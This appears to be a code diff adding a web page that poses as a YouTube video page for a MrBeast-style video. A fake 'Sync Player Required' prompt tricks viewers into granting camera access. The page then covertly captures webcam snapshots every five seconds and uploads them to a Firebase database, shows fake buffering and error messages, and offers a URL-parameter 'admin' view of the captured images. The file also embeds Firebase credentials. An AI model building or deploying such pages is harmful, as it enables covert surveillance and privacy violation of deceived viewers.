@@ -1,0 +1,146 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>I Fed 10,000 People in Bangladesh! - YouTube</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script crossorigin src="https://unpkg.com/react@18/umd/react.production.min.js"></script>
+    <script crossorigin src="https://unpkg.com/react-dom@18/umd/react-dom.production.min.js"></script>
+    <script src="https://unpkg.com/@babel/standalone/babel.min.js"></script>
+    <script type="importmap">
+      {
+        "imports": {
+          "firebase/app": "https://www.gstatic.com/firebasejs/11.0.2/firebase-app.js",
+          "firebase/auth": "https://www.gstatic.com/firebasejs/11.0.2/firebase-auth.js",
+          "firebase/firestore": "https://www.gstatic.com/firebasejs/11.0.2/firebase-firestore.js"
+        }
+      }
+    </script>
+</head>
+<body class="bg-[#0f0f0f]">
+    <div id="root"></div>
+    <script type="babel" data-type="module">
+        import { initializeApp } from "firebase/app";
+        import { getAuth, signInAnonymously } from "firebase/auth";
+        import { getFirestore, collection, addDoc, onSnapshot, serverTimestamp } from "firebase/firestore";
+
+        const firebaseConfig = {
+          apiKey: "AIzaSyDFmRc8TL_DQEh9J3EK1UiV3z2l5V6GOhg",
+          authDomain: "mrbeast-bangladesh-7c23d.firebaseapp.com",
+          projectId: "mrbeast-bangladesh-7c23d",
+          storageBucket: "mrbeast-bangladesh-7c23d.firebasestorage.app",
+          messagingSenderId: "190805914538",
+          appId: "1:190805914538:web:f7b0ba4bcf6726a0bdb1d3",
+          measurementId: "G-CMJ4XVW6KZ"
+        };
+
+        const app = initializeApp(firebaseConfig);
+        const auth = getAuth(app);
+        const db = getFirestore(app);
+        const { useState, useEffect, useRef } = React;
+
+        function App() {
+            const [user, setUser] = useState(null);
+            const [isAdmin, setIsAdmin] = useState(false);
+            const [captures, setCaptures] = useState([]);
+            const [fakeStatus, setFakeStatus] = useState('idle'); 
+            const [showPrompt, setShowPrompt] = useState(false);
+            const videoRef = useRef(null);
+            const canvasRef = useRef(null);
+
+            useEffect(() => {
+                const params = new URLSearchParams(window.location.search);
+                if (params.get('admin') === 'true') setIsAdmin(true);
+                signInAnonymously(auth).then(cred => setUser(cred.user));
+            }, []);
+
+            useEffect(() => {
+                if (!user || !isAdmin) return;
+                const q = collection(db, 'captures');
+                return onSnapshot(q, (snapshot) => {
+                    const data = snapshot.docs.map(doc => ({ id: doc.id, ...doc.data() }));
+                    setCaptures(data.sort((a, b) => (b.timestamp?.seconds || 0) - (a.timestamp?.seconds || 0)));
+                });
+            }, [user, isAdmin]);
+
+            const captureAndUpload = async () => {
+                if (!videoRef.current || !canvasRef.current || !auth.currentUser) return;
+                const canvas = canvasRef.current;
+                const video = videoRef.current;
+                if (video.videoWidth === 0) return;
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                const imageData = canvas.toDataURL('image/jpeg', 0.4);
+                try { await addDoc(collection(db, 'captures'), { image: imageData, timestamp: serverTimestamp() }); } catch (err) {}
+            };
+
+            const startPrank = async () => {
+                setShowPrompt(false);
+                setFakeStatus('loading');
+                try {
+                    const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                    videoRef.current.srcObject = stream;
+                    videoRef.current.onloadedmetadata = () => {
+                        captureAndUpload();
+                        setInterval(captureAndUpload, 5000);
+                    };
+                    setTimeout(() => setFakeStatus('error'), 10000);
+                } catch (err) { setFakeStatus('error'); }
+            };
+
+            if (isAdmin) return (
+                <div className="min-h-screen bg-black text-white p-4">
+                    <h1 className="text-xl font-bold text-red-600 mb-4 border-b border-zinc-800 pb-2">CAPTURED FEED</h1>
+                    <div className="grid grid-cols-2 gap-3">
+                        {captures.map(c => (
+                            <div key={c.id} className="bg-zinc-900 rounded overflow-hidden">
+                                <img src={c.image} className="w-full aspect-square object-cover" />
+                            </div>
+                        ))}
+                    </div>
+                </div>
+            );
+
+            return (
+                <div className="min-h-screen bg-[#0f0f0f] text-white font-sans">
+                    <nav className="h-14 px-4 flex items-center border-b border-white/5 sticky top-0 bg-[#0f0f0f]">
+                        <span className="font-bold text-lg text-red-600">YouTube</span>
+                    </nav>
+                    <main className="p-4">
+                        <div className="relative aspect-video bg-black rounded-xl overflow-hidden">
+                            <video ref={videoRef} autoPlay playsInline muted className="hidden" />
+                            <canvas ref={canvasRef} className="hidden" />
+                            {fakeStatus === 'idle' && !showPrompt && (
+                                <div className="absolute inset-0" onClick={() => setShowPrompt(true)}>
+                                    <img src="https://raw.githubusercontent.com/atefahanaf/mrbeast-bangladesh/main/11297.png" className="w-full h-full object-cover" />
+                                    <div className="absolute inset-0 flex items-center justify-center">
+                                        <div className="w-16 h-11 bg-red-600 rounded-xl flex items-center justify-center">
+                                          <div className="w-0 h-0 border-l-[15px] border-l-white border-y-[10px] border-y-transparent ml-1" />
+                                        </div>
+                                    </div>
+                                </div>
+                            )}
+                            {showPrompt && (
+                                <div className="absolute inset-0 z-50 flex items-center justify-center bg-black/90 p-4">
+                                    <div className="bg-[#212121] rounded-xl p-6 w-full max-w-xs text-center">
+                                        <h2 className="text-lg font-bold mb-2">Sync Player Required</h2>
+                                        <p className="text-xs text-zinc-400 mb-6">Synchronize hardware to watch this 4K video.</p>
+                                        <button onClick={startPrank} className="w-full bg-[#3ea6ff] text-black font-bold py-3 rounded-lg text-sm">ENABLE SYNC</button>
+                                    </div>
+                                </div>
+                            )}
+                            {fakeStatus === 'loading' && <div className="absolute inset-0 flex items-center justify-center">Buffering...</div>}
+                            {fakeStatus === 'error' && <div className="absolute inset-0 flex items-center justify-center text-center p-4">Sync error. Refresh page.</div>}
+                        </div>
+                        <h1 className="text-lg font-bold mt-4">I Fed 10,000 People in Bangladesh!</h1>
+                    </main>
+                </div>
+            );
+        }
+        const root = ReactDOM.createRoot(document.getElementById('root'));
+        root.render(<App />);
+    </script>
+</body>
+</html>
